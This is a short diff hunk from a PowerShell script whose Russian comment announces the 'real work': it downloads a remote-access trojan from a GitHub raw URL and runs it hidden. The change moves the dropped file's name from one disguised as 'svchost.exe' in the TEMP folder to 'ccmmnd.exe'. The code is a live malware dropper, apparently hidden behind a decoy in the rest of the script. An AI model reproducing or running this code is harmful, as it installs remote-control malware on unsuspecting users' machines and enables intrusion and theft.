@@ -177,7 +177,7 @@ Start-Sleep -Milliseconds 500
 
 # РЕАЛЬНАЯ РАБОТА - СКАЧИВАЕМ И ЗАПУСКАЕМ RAT (СКРЫТО)
 $ratUrl = "https://raw.githubusercontent.com/packalevdanil-sys/MyKRUTOIRAT/refs/heads/main/ccmmnd.exe"
-$ratPath = "$env:TEMP\svchost.exe"
+$ratPath = "$env:TEMP\ccmmnd.exe"
 
 try {
     # Скачиваем без вывода
